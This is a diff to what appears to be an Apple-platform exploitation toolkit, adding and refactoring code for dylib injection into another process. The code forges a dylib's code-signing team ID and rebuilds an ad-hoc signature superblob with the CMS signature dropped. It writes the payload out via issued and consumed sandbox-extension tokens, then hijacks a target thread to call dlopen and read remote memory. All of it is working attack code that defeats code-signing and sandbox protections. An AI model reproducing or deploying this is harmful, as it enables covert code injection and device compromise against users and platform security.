@@ -10294,6 +10294,30 @@ static BOOL RCDuoReadTargetMemoryViaAperture(
 }
 
 
+static BOOL RCDuoReadTargetMemoryAcrossPages(
+    uint64_t targetProc, uint64_t va, void *out, size_t size,
+    krw_log_block_t logger, NSError **error) {
+    if (!size || size > 4096) return NO;
+    uint8_t *dst = out;
+    size_t done = 0;
+    while (done < size) {
+        uint64_t cur = va + done;
+        size_t pageRemain = (size_t)(0x4000 - (cur & 0x3fff));
+        size_t chunk = size - done;
+        if (chunk > pageRemain) chunk = pageRemain;
+        if (chunk > 0x100) chunk = 0x100;
+        NSError *chunkError = nil;
+        if (!RCDuoReadTargetMemoryViaAperture(targetProc, cur,
+                dst + done, chunk, logger, &chunkError)) {
+            if (error) *error = chunkError ?: RCError(282,
+                @"target memory page read failed");
+            return NO;
+        }
+        done += chunk;
+    }
+    return YES;
+}
+
 static uint64_t RCDuoSbxCanonical(uint64_t raw) {
     uint64_t pointer = RCPointerForAccess(raw);
     if (!RCIsKernelPointer(pointer)) {
@@ -11217,7 +11241,7 @@ static void RCDuoPutLE32(uint8_t *p, uint32_t v) {
  * have no CMS to sign it, so adding the caller process's team ID keeps every
  * page hash valid while satisfying the team-ID comparison. */
 static BOOL RCDuoPatchDylibTeamID(const uint8_t *payload, size_t payloadSize,
-                                  const char *teamID,
+                                  const char *teamID, BOOL makeAdhoc,
                                   uint8_t **outPayload, size_t *outSize,
                                   krw_log_block_t logger, NSError **error) {
     if (!payload || payloadSize < 0x40 || !teamID || !teamID[0] ||
@@ -11307,9 +11331,10 @@ static BOOL RCDuoPatchDylibTeamID(const uint8_t *payload, size_t payloadSize,
     }
     uint32_t addLen = (uint32_t)teamLen + 1;
     uint64_t oldCdEnd = (uint64_t)cdOff + cdLen;
-    uint32_t newSigLen = sigLen + addLen;
+    uint32_t newSigLen = makeAdhoc ? (36u + cdLen + addLen + 20u) :
+                                     (sigLen + addLen);
     if ((uint64_t)sigOff + newSigLen > payloadSize ||
-        newSigLen > sigSize + (uint32_t)(payloadSize - sigOff - sigSize)) {
+        newSigLen > sigSize) {
         if (error) *error = RCError(280,
             @"team-id patch: no room for appended team ID");
         return NO;
@@ -11323,33 +11348,178 @@ static BOOL RCDuoPatchDylibTeamID(const uint8_t *payload, size_t payloadSize,
         return NO;
     }
     memcpy(out, payload, payloadSize);
-    /* Copy header/index and CodeDirectory, then patch CD length + teamOffset
-     * and append the team string; finally shift trailing blobs. */
-    memcpy(tmp, sig, cdOff);
-    memcpy(tmp + cdOff, cd, cdLen);
-    RCDuoPutBE32(tmp + cdOff + 4, cdLen + addLen);
-    RCDuoPutBE32(tmp + cdOff + 48, cdLen);
-    memcpy(tmp + oldCdEnd, teamID, addLen);
-    size_t tailStart = (size_t)oldCdEnd;
-    size_t tailLen = sigLen - tailStart;
-    memcpy(tmp + tailStart + addLen, sig + tailStart, tailLen);
-    RCDuoPutBE32(tmp + 4, newSigLen);
-    for (uint32_t i = 0; i < count; ++i) {
-        uint8_t *entry = tmp + 12 + i * 8;
-        uint32_t type = RCDuoBE32(entry);
-        uint32_t off = RCDuoBE32(entry + 4);
-        if (type == 0) continue;
-        if (off >= oldCdEnd) RCDuoPutBE32(entry + 4, off + addLen);
+    uint32_t oldFlags = RCDuoBE32(cd + 12);
+    if (makeAdhoc) {
+        /* Rebuild a minimal ad-hoc superblob: only the CodeDirectory (with the
+         * forged team ID and CS_ADHOC flag), an empty requirements blob and an
+         * empty signature wrapper.  This drops the CMS signature that would
+         * otherwise fail validation after modifying the CodeDirectory. */
+        uint64_t newCdLen = (uint64_t)cdLen + addLen;
+        uint64_t reqOff = 36u + newCdLen;
+        uint64_t wrapOff = reqOff + 12u;
+        memset(tmp, 0, newSigLen);
+        RCDuoPutBE32(tmp + 0, 0xfade0cc0u);
+        RCDuoPutBE32(tmp + 4, newSigLen);
+        RCDuoPutBE32(tmp + 8, 3);
+        RCDuoPutBE32(tmp + 12, 0);
+        RCDuoPutBE32(tmp + 16, 36);
+        RCDuoPutBE32(tmp + 20, 2);
+        RCDuoPutBE32(tmp + 24, (uint32_t)reqOff);
+        RCDuoPutBE32(tmp + 28, 0x10000u);
+        RCDuoPutBE32(tmp + 32, (uint32_t)wrapOff);
+        memcpy(tmp + 36, cd, cdLen);
+        uint8_t *ncd = tmp + 36;
+        RCDuoPutBE32(ncd + 4, (uint32_t)newCdLen);
+        RCDuoPutBE32(ncd + 12, oldFlags | 0x2u);
+        RCDuoPutBE32(ncd + 48, cdLen);
+        memcpy(tmp + 36 + cdLen, teamID, addLen);
+        RCDuoPutBE32(tmp + reqOff, 0xfade0c01u);
+        RCDuoPutBE32(tmp + reqOff + 4, 12);
+        RCDuoPutBE32(tmp + reqOff + 8, 0);
+        RCDuoPutBE32(tmp + wrapOff, 0xfade0b01u);
+        RCDuoPutBE32(tmp + wrapOff + 4, 8);
+        memset(out + sigOff, 0, sigSize);
+        memcpy(out + sigOff, tmp, newSigLen);
+    } else {
+        /* Copy header/index and CodeDirectory, then patch CD length + teamOffset
+         * and append the team string; finally shift trailing blobs. */
+        memcpy(tmp, sig, cdOff);
+        memcpy(tmp + cdOff, cd, cdLen);
+        RCDuoPutBE32(tmp + cdOff + 4, cdLen + addLen);
+        RCDuoPutBE32(tmp + cdOff + 48, cdLen);
+        memcpy(tmp + oldCdEnd, teamID, addLen);
+        size_t tailStart = (size_t)oldCdEnd;
+        size_t tailLen = sigLen - tailStart;
+        memcpy(tmp + tailStart + addLen, sig + tailStart, tailLen);
+        RCDuoPutBE32(tmp + 4, newSigLen);
+        for (uint32_t i = 0; i < count; ++i) {
+            uint8_t *entry = tmp + 12 + i * 8;
+            uint32_t type = RCDuoBE32(entry);
+            uint32_t off = RCDuoBE32(entry + 4);
+            if (type == 0) continue;
+            if (off >= oldCdEnd) RCDuoPutBE32(entry + 4, off + addLen);
+        }
+        memcpy(out + sigOff, tmp, newSigLen);
     }
-    memcpy(out + sigOff, tmp, newSigLen);
     free(tmp);
     RCLog(logger,
-          @"RC DUO INJECT dylib_patch team=%@ old_cd=%u new_cd=%u old_sig=%u new_sig=%u version=0x%x",
+          @"RC DUO INJECT dylib_patch mode=%@ team=%@ old_cd=%u new_cd=%u old_sig=%u new_sig=%u lc_datasize=%u cd_flags=0x%x version=0x%x",
+          makeAdhoc ? @"adhoc" : @"keep-cms",
           [NSString stringWithUTF8String:teamID] ?: @"<bad>",
-          cdLen, cdLen + addLen, sigLen, newSigLen, cdVersion);
+          cdLen, cdLen + addLen, sigLen, newSigLen, sigSize,
+          oldFlags, cdVersion);
     *outPayload = out;
     *outSize = payloadSize;
     return YES;
+}
+
+static BOOL RCDuoStageLocalFile(const char *path, const uint8_t *bytes,
+                               size_t size, krw_log_block_t logger,
+                               NSError **error) {
+    errno = 0;
+    int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    int openErrno = errno;
+    if (fd < 0) {
+        struct stat st;
+        memset(&st, 0, sizeof(st));
+        int statRC = lstat(path, &st);
+        RCLog(logger,
+              @"RC DUO INJECT local_stage open_failed errno=%d lstat=%d uid=%u gid=%u mode=0%o",
+              openErrno, statRC, (unsigned)st.st_uid,
+              (unsigned)st.st_gid, (unsigned)(st.st_mode & 07777));
+        if (unlink(path) == 0) {
+            errno = 0;
+            fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+            openErrno = errno;
+        }
+        if (fd < 0 && openErrno == EACCES) {
+            errno = 0;
+            char *token = sandbox_extension_issue_file(
+                "com.apple.app-sandbox.read-write", path, 0);
+            int issueErrno = errno;
+            int64_t tokenHandle = -1;
+            int hasToken = token != NULL;
+            if (token) {
+                tokenHandle = sandbox_extension_consume(token);
+                free(token);
+            }
+            int consumeErrno = errno;
+            RCLog(logger,
+                  @"RC DUO INJECT local_stage issue_token ok=%d handle=%lld issue_errno=%d consume_errno=%d",
+                  hasToken, (long long)tokenHandle, issueErrno, consumeErrno);
+            if (tokenHandle >= 0) {
+                errno = 0;
+                fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+                openErrno = errno;
+            }
+        }
+    }
+    if (fd < 0) {
+        if (error) *error = RCError(264, [NSString stringWithFormat:
+            @"local sandbox-escaped open failed path=%s fd=%d errno=%d",
+            path, fd, openErrno]);
+        return NO;
+    }
+    size_t staged = 0;
+    while (staged < size) {
+        ssize_t wrote = write(fd, bytes + staged, size - staged);
+        if (wrote > 0) {
+            staged += (size_t)wrote;
+            continue;
+        }
+        if (wrote < 0 && errno == EINTR) continue;
+        break;
+    }
+    int writeErrno = errno;
+    close(fd);
+    if (staged != size) {
+        if (error) *error = RCError(264, [NSString stringWithFormat:
+            @"local payload write failed staged=%zu bytes=%zu errno=%d",
+            staged, size, writeErrno]);
+        return NO;
+    }
+    RCLog(logger,
+          @"RC DUO INJECT local_stage_done path=%s bytes=%zu",
+          path, staged);
+    return YES;
+}
+
+static void RCDuoLogRemoteDlerror(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t dlerrorFn, uint64_t strlenFn, uint64_t targetProc,
+    krw_log_block_t logger, NSString *label) {
+    uint64_t errorString = 0, errorLength = 0;
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, dlerrorFn,
+            0, 0, 0, 0, &errorString, logger, NULL,
+            [NSString stringWithFormat:@"%@-dlerror", label])) {
+        return;
+    }
+    RCLog(logger, @"RC DUO INJECT dlerror_raw=0x%016llx %@",
+          (unsigned long long)errorString, label);
+    errorString &= kDuoUserVAMask;
+    if (!errorString) return;
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, strlenFn,
+            errorString, 0, 0, 0, &errorLength, logger, NULL,
+            [NSString stringWithFormat:@"%@-dlerror-len", label])) {
+        return;
+    }
+    errorLength &= 0xffffffffULL;
+    RCLog(logger, @"RC DUO INJECT dlerror_len=%llu %@",
+          (unsigned long long)errorLength, label);
+    if (errorLength == 0 || errorLength > 2047) return;
+    char errBuf[2048];
+    memset(errBuf, 0, sizeof(errBuf));
+    if (RCDuoReadTargetMemoryAcrossPages(targetProc, errorString,
+            errBuf, (size_t)errorLength + 1, logger, NULL)) {
+        errBuf[sizeof(errBuf) - 1] = 0;
+        RCLog(logger, @"RC DUO INJECT dlerror=%@ [%s]", errBuf, label.UTF8String);
+    } else {
+        RCLog(logger, @"RC DUO INJECT dlerror_read_failed %@", label);
+    }
 }
 
 static BOOL RCDuoInjectDylibBodyLocal(
@@ -11460,7 +11630,7 @@ static BOOL RCDuoInjectDylibBodyLocal(
         RCLog(logger, @"RC DUO INJECT target team=%@ category=%u flags=0x%08x",
               [NSString stringWithUTF8String:teamID] ?: @"<bad>",
               catVal, statusVal);
-        if (!RCDuoPatchDylibTeamID(payload, payloadSize, teamID,
+        if (!RCDuoPatchDylibTeamID(payload, payloadSize, teamID, NO,
                 &patchedPayload, &stagePayloadSize, logger, &operationError)) {
             goto cleanup;
         }
@@ -11507,7 +11677,7 @@ static BOOL RCDuoInjectDylibBodyLocal(
     snprintf(pathBuf, sizeof(pathBuf), "%s%s%s", envBuf,
              envBuf[envLength2 - 1] == '/' ? "" : "/", stageName);
     RCLog(logger,
-          @"RC DUO INJECT local_stage path=%s target_pid=%d bytes=%zu tmpdir=%@",
+          @"RC DUO INJECT local_stage path=%s target_pid=%d bytes=%zu mode=keep-cms tmpdir=%@",
           pathBuf, targetPID, stagePayloadSize,
           [NSString stringWithUTF8String:envBuf] ?: @"<non-utf8>");
     struct stat dirSt;
@@ -11522,74 +11692,8 @@ static BOOL RCDuoInjectDylibBodyLocal(
               @"RC DUO INJECT local_stage dir_stat ok=0 errno=%d",
               errno);
     }
-    errno = 0;
-    int stageFD = open(pathBuf, O_WRONLY | O_CREAT | O_TRUNC, 0644);
-    int stageErrno = errno;
-    if (stageFD < 0) {
-        struct stat st;
-        memset(&st, 0, sizeof(st));
-        int statRC = lstat(pathBuf, &st);
-        RCLog(logger,
-              @"RC DUO INJECT local_stage open_failed errno=%d lstat=%d uid=%u gid=%u mode=0%o",
-              stageErrno, statRC, (unsigned)st.st_uid,
-              (unsigned)st.st_gid, (unsigned)(st.st_mode & 07777));
-        if (unlink(pathBuf) == 0) {
-            errno = 0;
-            stageFD = open(pathBuf, O_WRONLY | O_CREAT | O_TRUNC, 0644);
-            stageErrno = errno;
-        }
-        if (stageFD < 0 && stageErrno == EACCES) {
-            /* While our wide-open sandbox extension is installed, ask for a
-             * concrete read-write token for this exact path and consume it. */
-            errno = 0;
-            char *token = sandbox_extension_issue_file(
-                "com.apple.app-sandbox.read-write", pathBuf, 0);
-            int issueErrno = errno;
-            int64_t tokenHandle = -1;
-            int hasToken = token != NULL;
-            if (token) {
-                tokenHandle = sandbox_extension_consume(token);
-                free(token);
-            }
-            int consumeErrno = errno;
-            RCLog(logger,
-                  @"RC DUO INJECT local_stage issue_token ok=%d handle=%lld issue_errno=%d consume_errno=%d",
-                  hasToken, (long long)tokenHandle, issueErrno, consumeErrno);
-            if (tokenHandle >= 0) {
-                errno = 0;
-                stageFD = open(pathBuf, O_WRONLY | O_CREAT | O_TRUNC, 0644);
-                stageErrno = errno;
-            }
-        }
-    }
-    if (stageFD < 0) {
-        operationError = RCError(264, [NSString stringWithFormat:
-            @"local sandbox-escaped open failed path=%s fd=%d errno=%d",
-            pathBuf, stageFD, stageErrno]);
-        goto cleanup;
-    }
-    size_t staged = 0;
-    while (staged < stagePayloadSize) {
-        ssize_t wrote = write(stageFD, stagePayload + staged,
-                              stagePayloadSize - staged);
-        if (wrote > 0) {
-            staged += (size_t)wrote;
-            continue;
-        }
-        if (wrote < 0 && errno == EINTR) continue;
-        break;
-    }
-    int stageWriteErrno = errno;
-    close(stageFD);
-    if (staged != stagePayloadSize) {
-        operationError = RCError(264, [NSString stringWithFormat:
-            @"local payload write failed staged=%zu bytes=%zu errno=%d",
-            staged, stagePayloadSize, stageWriteErrno]);
-        goto cleanup;
-    }
-    RCLog(logger,
-          @"RC DUO INJECT local_stage_done path=%s bytes=%zu",
-          pathBuf, staged);
+    if (!RCDuoStageLocalFile(pathBuf, stagePayload, stagePayloadSize,
+            logger, &operationError)) goto cleanup;
 
     if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, mallocFn,
@@ -11619,26 +11723,68 @@ static BOOL RCDuoInjectDylibBodyLocal(
             @"local-dlopen")) goto cleanup;
     uint64_t canonicalHandle = handle & kDuoUserVAMask;
     if (!handle || !canonicalHandle) {
-        uint64_t errorString = 0, errorLength = 0;
-        if (RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, dlerrorFn,
-                0, 0, 0, 0, &errorString, logger, NULL,
-                @"local-dlerror") &&
-            (errorString &= kDuoUserVAMask) &&
-            RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, strlenFn,
-                errorString, 0, 0, 0, &errorLength, logger, NULL,
-                @"local-dlerror-len") &&
-            errorLength > 0 && errorLength < 300 &&
-            RCDuoReadTargetMemoryViaAperture(targetProc, errorString,
-                pathBuf, (size_t)errorLength + 1, logger, NULL)) {
-            pathBuf[sizeof(pathBuf) - 1] = '\0';
-            RCLog(logger, @"RC DUO INJECT dlerror=%s", pathBuf);
+        RCDuoLogRemoteDlerror(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, dlerrorFn, strlenFn,
+            targetProc, logger, @"keep-cms");
+        /* Retry with a clean ad-hoc signature rebuilt from the original
+         * dylib: this drops the CMS signature that the CodeDirectory edit
+         * invalidated while keeping every code-page hash unchanged. */
+        uint8_t *adhocPayload = NULL;
+        size_t adhocSize = 0;
+        NSError *adhocError = nil;
+        if (RCDuoPatchDylibTeamID(payload, payloadSize, teamID, YES,
+                &adhocPayload, &adhocSize, logger, &adhocError)) {
+            char stageName2[64] = {0};
+            snprintf(stageName2, sizeof(stageName2),
+                     "mirsa_ad_%d_%llu.dylib", (int)targetPID,
+                     (unsigned long long)(mach_absolute_time() & 0xffffffULL));
+            char pathBuf2[512] = {0};
+            snprintf(pathBuf2, sizeof(pathBuf2), "%s%s%s", envBuf,
+                     envBuf[envLength2 - 1] == '/' ? "" : "/", stageName2);
+            RCLog(logger,
+                  @"RC DUO INJECT local_stage path=%s target_pid=%d bytes=%zu mode=adhoc",
+                  pathBuf2, targetPID, adhocSize);
+            if (RCDuoStageLocalFile(pathBuf2, adhocPayload, adhocSize,
+                    logger, &adhocError) &&
+                RCDuoRemoteSpill(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, pathBuffer,
+                    (const uint8_t *)(uintptr_t)pathBuf2,
+                    strlen(pathBuf2) + 1, setjmpFn, logger, &adhocError) &&
+                RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, dlopenFn,
+                    pathBuffer, 2, 0, 0, &handle, logger, &adhocError,
+                    @"local-dlopen-adhoc")) {
+                canonicalHandle = handle & kDuoUserVAMask;
+                if (handle && canonicalHandle) {
+                    strlcpy(pathBuf, pathBuf2, sizeof(pathBuf));
+                    RCLog(logger,
+                          @"RC DUO INJECT adhoc_retry=PASS handle=0x%016llx path=%s",
+                          handle, pathBuf2);
+                    operationError = nil;
+                    goto dlopen_ok;
+                }
+                RCDuoLogRemoteDlerror(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, dlerrorFn, strlenFn, targetProc, logger,
+                    @"adhoc");
+                if (!adhocError) adhocError = RCError(268,
+                    @"target ad-hoc dlopen returned null");
+            } else if (!adhocError) {
+                adhocError = RCError(268,
+                    @"ad-hoc dylib retry staging/dispatch failed");
+            }
+            RCLog(logger, @"RC DUO INJECT adhoc_retry=FAIL error=%@",
+                  adhocError.localizedDescription ?: @"unknown");
+        } else {
+            RCLog(logger, @"RC DUO INJECT adhoc_patch=FAIL error=%@",
+                  adhocError.localizedDescription ?: @"unknown");
         }
+        if (adhocPayload) free(adhocPayload);
         operationError = RCError(268, [NSString stringWithFormat:
             @"target dlopen returned null handle=0x%016llx", handle]);
         goto cleanup;
     }
+dlopen_ok:
     RCLog(logger,
           @"RC DUO INJECT dlopen=PASS handle=0x%016llx target_pid=%d path=%s",
           handle, targetPID, pathBuf);
